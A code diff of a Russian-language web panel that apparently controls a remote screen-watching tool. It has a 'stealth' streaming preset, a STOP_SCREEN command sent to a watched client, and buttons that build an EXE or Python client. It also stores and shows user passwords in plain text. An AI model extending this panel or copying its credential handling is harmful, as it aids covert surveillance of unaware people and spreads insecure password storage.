-    document.getElementById("btnPresetFast").onclick = () => {
-      document.getElementById("streamQuality").value = "35";
-      document.getElementById("streamFps").value = "60";
-      pushStreamCfg();
-      showToast("Применён пресет: Быстрый стрим (60 FPS)");
-    };
-
-    document.getElementById("btnPresetStealth").onclick = () => {
-      document.getElementById("streamQuality").value = "35";
-      document.getElementById("streamFps").value = "3";
-      pushStreamCfg();
-      showToast("Применён пресет: Скрытный");
-    };
-
-    document.getElementById("btnClearEvents").onclick = () => {
-      panelEvents = [];
-      document.getElementById("panelEventsBox").textContent = "Журнал событий панели очищен.";
-    };
-
-    document.getElementById("btnReg").onclick = () => {
-      const login = document.getElementById("regLogin").value.trim();
-      const password = document.getElementById("regPass").value;
-      if (!login || !password) return;
-      const list = getUsers();
-      if (list.some((x) => x.login === login)) return;
-      list.push({ login, password, banned: false, banText: "" });
-      setUsers(list);
-      document.getElementById("regLogin").value = "";
-      document.getElementById("regPass").value = "";
-      drawUsers();
-    };
-
-    function drawUsers() {
-      const list = getUsers();
-      const tb = document.getElementById("usersBody");
-      tb.innerHTML = "";
-      list.forEach((u, idx) => {
-        const tr = document.createElement("tr");
-        tr.innerHTML = `
-          <td>${escapeHtml(u.login)}</td>
-          <td>${escapeHtml(u.password)}</td>
-          <td>${u.banned ? "Заблокирован" : "Активен"}</td>
-          <td>${escapeHtml(u.banText || "-")}</td>
-          <td>
-            <button style="width:auto; margin-top:0;" onclick="chgUser(${idx})">Изменить</button>
-            <button class="danger" style="width:auto; margin-top:0;" onclick="banUser(${idx})">${u.banned ? "Разблок" : "Заблокировать"}</button>
-          </td>
-        `;
-        tb.appendChild(tr);
-      });
-    }
-
-    window.chgUser = (idx) => {
-      const list = getUsers();
-      const l = prompt("Новый логин:", list[idx].login);
-      const p = prompt("Новый пароль:", list[idx].password);
-      if (l && p) {
-        list[idx].login = l.trim();
-        list[idx].password = p;
-        setUsers(list);
-        drawUsers();
-      }
-    };
-
-    window.banUser = (idx) => {
-      const list = getUsers();
-      if (!list[idx].banned) {
-        const txt = prompt("Текст блокировки:", "Вы заблокированы");
-        list[idx].banned = true;
-        list[idx].banText = txt || "Вы заблокированы";
-      } else {
-        list[idx].banned = false;
-        list[idx].banText = "";
-      }
-      setUsers(list);
-      drawUsers();
-    };
-
-    window.addEventListener("beforeunload", () => {
-      if (activeWatchId) sendCmd(activeWatchId, "STOP_SCREEN", {}, true);
-    });
-
-    const saved = localStorage.getItem(SESSION_KEY);
-    if (saved) {
-      const p = JSON.parse(saved);
-      const found = getUsers().find((x) => x.login === p.login && x.password === p.password);
-      if (found && !found.banned) {
-        session = { login: found.login, password: found.password };
-        showApp();
-      } else {
-        localStorage.removeItem(SESSION_KEY);
+        statusEl.textContent = "";
+        errEl.textContent = "Ошибка запроса сборки: " + e.message;
       }
     }
+
+    document.getElementById("buildExeBtn").onclick = () => triggerBuild(false);
+    document.getElementById("downloadPyBtn").onclick = () => triggerBuild(true);
+
+    // Автовосстановление сохранённой сессии
+    try {
+      const saved = JSON.parse(localStorage.getItem(SESSION_KEY) || "null");
+      if (saved && saved.login && saved.password) {
+        openPanelWithSession(saved.login, saved.password);
+      }
+    } catch (e) {}
   </script>
 </body>
-
 </html>
